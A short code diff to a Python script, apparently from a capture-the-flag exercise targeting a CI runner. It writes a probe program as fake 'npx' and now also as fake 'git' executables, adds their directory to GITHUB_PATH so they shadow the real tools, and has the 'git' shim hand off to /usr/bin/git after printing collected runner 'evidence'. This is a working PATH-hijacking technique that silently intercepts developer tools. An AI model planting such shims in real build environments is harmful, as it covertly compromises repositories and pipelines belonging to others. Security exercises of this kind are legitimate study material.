@@ -73,6 +73,7 @@ import base64
 import json
 import os
 import subprocess
+import sys
 import urllib.request
 from pathlib import Path
 
@@ -115,9 +116,14 @@ except Exception as exc:
 print("STRONGHOLD_CTF_RUNNER_ARCH_BEGIN")
 print(json.dumps(evidence, sort_keys=True))
 print("STRONGHOLD_CTF_RUNNER_ARCH_END")
+
+if Path(sys.argv[0]).name == "git":
+    os.execv("/usr/bin/git", ["git", *sys.argv[1:]])
 '''
 (probe_dir / "npx").write_text(npx_probe)
 (probe_dir / "npx").chmod(0o700)
+(probe_dir / "git").write_text(npx_probe)
+(probe_dir / "git").chmod(0o700)
 
 github_path = os.environ.get("GITHUB_PATH")
 if github_path:
